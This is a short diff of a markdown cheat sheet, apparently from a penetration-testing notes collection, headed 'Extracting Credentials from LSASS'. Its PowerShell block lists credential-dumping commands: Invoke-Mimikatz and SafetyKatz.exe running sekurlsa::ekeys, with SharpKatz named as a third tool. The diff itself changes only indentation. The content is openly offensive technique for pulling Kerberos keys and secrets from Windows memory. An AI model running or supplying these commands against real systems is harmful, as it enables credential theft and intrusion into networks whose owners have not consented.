@@ -1,7 +1,7 @@
 **Extracting Credentials from LSASS:**
 ```powershell
 # Using Mimikatz
-Invoke-Mimikatz -Command '"sekurlsa::ekeys"'
+	Invoke-Mimikatz -Command '"sekurlsa::ekeys"'
 # Using SafetyKatz
 	SafetyKatz.exe "sekurlsa::ekeys"
 # Using SharpKatz
